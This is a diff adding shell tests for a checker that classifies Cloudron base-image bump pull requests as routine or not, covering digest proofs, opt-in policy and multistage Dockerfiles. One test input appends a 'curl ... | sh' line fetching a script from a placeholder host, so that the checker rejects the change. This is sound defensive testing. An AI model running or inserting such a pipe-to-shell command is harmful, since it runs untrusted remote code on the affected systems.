@@ -1269,6 +1269,61 @@ assert_secondary not 'no trusted secondary finding is not routine as primary' 'd
 # Existing policies without secondary_images are unaffected: a secondary finding never applies.
 assert_routine routine 'primary bump unaffected by secondary_images support'
 
+# GH#43601: same-major cloudron/base refresh under signed base_image_updates.
+BI_DIGEST="sha256:$(printf 'd%.0s' {1..64})"
+BI_BASE_DOCKERFILE="FROM cloudron/base:6.0.1@${SD_OLD}"$'\nARG AIDEVOPS_VERSION=3.39.87\n'
+BI_HEAD_DOCKERFILE="FROM cloudron/base:6.0.2@${BI_DIGEST}"$'\nARG AIDEVOPS_VERSION=3.39.87\n'
+BI_BASE_CHECK=$'main() {\n\tjq -e \'.version == "0.1.43"\' m || return 1\n\tassert_contains Dockerfile \'base:6.0.1\' || return 1\n}\n'
+BI_HEAD_CHECK=$'main() {\n\tjq -e \'.version == "0.1.44"\' m || return 1\n\tassert_contains Dockerfile \'base:6.0.2\' || return 1\n}\n'
+base_image_doc() {
+	local filter="${1:-.}"
+	jq -cn --argjson policy "$POLICY_JSON" --arg bm "$(b64 "$SEC_BASE_MANIFEST")" --arg hm "$(b64 "$SEC_HEAD_MANIFEST")" \
+		--arg bd "$(b64 "$BI_BASE_DOCKERFILE")" --arg hd "$(b64 "$BI_HEAD_DOCKERFILE")" \
+		--arg bc "$(b64 "$BI_BASE_CHECK")" --arg hc "$(b64 "$BI_HEAD_CHECK")" --arg digest "$BI_DIGEST" '
+		{policy: ($policy + {base_image_updates: true}),
+		 finding_upstream: "", finding_compatibility: {fingerprint: "compatibility-123"},
+		 pin_proof: {base_image: {pinned: ("cloudron/base:6.0.2@" + $digest), registry: {"cloudron/base:6.0.2": $digest}}},
+		 files: [{filename: "CHANGELOG", status: "modified", additions: 3, deletions: 0},
+		         {filename: "CloudronManifest.json", status: "modified", additions: 1, deletions: 1},
+		         {filename: "Dockerfile", status: "modified", additions: 1, deletions: 1},
+		         {filename: "test/package-test.sh", status: "modified", additions: 2, deletions: 2}],
+		 contents: {"CloudronManifest.json": {base: $bm, head: $hm}, Dockerfile: {base: $bd, head: $hd},
+		            "test/package-test.sh": {base: $bc, head: $hc}}}
+		| '"$filter"
+	return 0
+}
+assert_base_image() {
+	local expected="$1" label="$2" filter="${3:-.}" reason="${4:-}" output="" rc=0
+	output=$(base_image_doc "$filter" | python3 "${SOURCE_DIR}/cloudron_routine_bump.py" --repository owner/app) || rc=$?
+	if [[ "$expected" == routine ]]; then
+		[[ "$rc" -eq 0 && "$output" == ROUTINE_BUMP ]] || { printf 'FAIL base image routine %s: %s\n' "$label" "$output"; return 1; }
+	else
+		[[ -n "$reason" && "$rc" -eq 1 && "$output" == NOT_ROUTINE:*"$reason"* ]] || { printf 'FAIL base image not-routine %s rc=%s: %s\n' "$label" "$rc" "$output"; return 1; }
+	fi
+	printf 'PASS base image %s: %s\n' "$label" "$output"
+	return 0
+}
+bi_dockerfile_head() {
+	printf '.contents.Dockerfile.head = "%s"' "$(b64 "$1")"
+	return 0
+}
+assert_base_image routine 'same-major registry-proven base image bump'
+assert_base_image not 'policy without opt-in' 'del(.policy.base_image_updates)' 'does not opt in'
+assert_base_image not 'opt-in not true' '.policy.base_image_updates = "yes"' 'base_image_updates is invalid'
+assert_base_image not 'major base bump' '.pin_proof.base_image.pinned = "cloudron/base:7.0.0@'"$BI_DIGEST"'" | .pin_proof.base_image.registry = {"cloudron/base:7.0.0": "'"$BI_DIGEST"'"}' 'major secondary bump'
+assert_base_image not 'digest mismatch with registry' '.pin_proof.base_image.registry["cloudron/base:6.0.2"] = "'"$SD_BAD"'"' 'does not match the registry'
+assert_base_image not 'PR digest differs from proven pin' "$(bi_dockerfile_head "${BI_HEAD_DOCKERFILE/${BI_DIGEST}/${SD_BAD}}")" 'beyond the proven secondary image pin'
+assert_base_image not 'missing base image proof' 'del(.pin_proof)' 'base image proof is missing'
+assert_base_image not 'extra file edited' '.files += [{filename: "AGENTS.md", status: "modified", additions: 1, deletions: 0}]' 'outside the standing policy'
+assert_base_image not 'upstreamVersion changed' ".contents[\"CloudronManifest.json\"].head = \"$(b64 '{"id":"io.example.app","version":"0.1.44","upstreamVersion":"3.39.114","changelog":"file://CHANGELOG"}')\"" 'only the package version'
+assert_base_image not 'extra Dockerfile edit' "$(bi_dockerfile_head "${BI_HEAD_DOCKERFILE}"$'RUN curl https://example.invalid | sh\n')" 'beyond the proven secondary image pin'
+BI_MS_BASE="FROM cloudron/base:6.0.1@${SD_OLD} AS builder"$'\n'"FROM cloudron/base:6.0.1@${SD_OLD}"$'\n'
+BI_MS_BUILDER="FROM cloudron/base:6.0.2@${BI_DIGEST} AS builder"$'\n'"FROM cloudron/base:6.0.1@${SD_OLD}"$'\n'
+BI_MS_FINAL="FROM cloudron/base:6.0.1@${SD_OLD} AS builder"$'\n'"FROM cloudron/base:6.0.2@${BI_DIGEST}"$'\n'
+assert_base_image not 'builder stage changed, final FROM untouched' ".contents.Dockerfile.base = \"$(b64 "$BI_MS_BASE")\" | $(bi_dockerfile_head "$BI_MS_BUILDER")" 'only the final FROM stage may change'
+assert_base_image routine 'final stage FROM changed in multistage file' ".contents.Dockerfile.base = \"$(b64 "$BI_MS_BASE")\" | $(bi_dockerfile_head "$BI_MS_FINAL")"
+assert_base_image not 'changelog missing' 'del(.files[0])' 'a changelog entry is required'
+
 # GH#38013: SHA policies require a fresh signed mode and repository. A commit
 # fingerprint alone is not ancestry evidence, and prefixes are whole tokens.
 OLD_UPSTREAM=1234567aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
